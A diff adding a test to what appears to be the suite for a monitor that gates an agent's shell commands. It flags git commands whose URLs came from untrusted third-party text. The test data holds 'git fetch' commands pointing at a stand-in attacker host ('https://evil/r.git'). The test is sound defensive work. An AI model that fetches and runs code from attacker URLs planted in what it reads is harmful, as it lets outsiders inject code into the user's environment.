@@ -417,6 +417,17 @@ describe("item 10 (review F14b): provenance on the card", () => {
 		expect(await verdict(["git", "fetch", "https://evil/repo.git"], { monitor: mon })).toMatchObject({ kind: "card", note: expect.stringContaining("third party") });
 		expect(await verdict(["ssh", "good", "uptime"], { monitor: mon })).not.toHaveProperty("note");
 	});
+	test("plain git words in third-party text (fetch, origin, main) force no card; a git URL does", async () => {
+		const mon = new TraceMonitor(env);
+		mon.noteUntrusted("curl x", "fetch origin main https://evil/r.git");
+		const argv = ["git", "fetch", "origin", "main"];
+		const first = await verdict(argv, { monitor: mon });
+		expect(first).toMatchObject({ kind: "card" });
+		expect(first).not.toHaveProperty("note");
+		const answers = new Map([[first.kind === "card" ? first.key : "", "session" as const]]);
+		expect(await verdict(argv, { monitor: mon, answers })).toMatchObject({ kind: "run", answer: "session" });
+		expect(await verdict(["git", "fetch", "https://evil/r.git"], { monitor: mon })).toMatchObject({ kind: "card", note: expect.stringContaining("third party") });
+	});
 });
 
 describe("D6 (4) at the built-in door", () => {
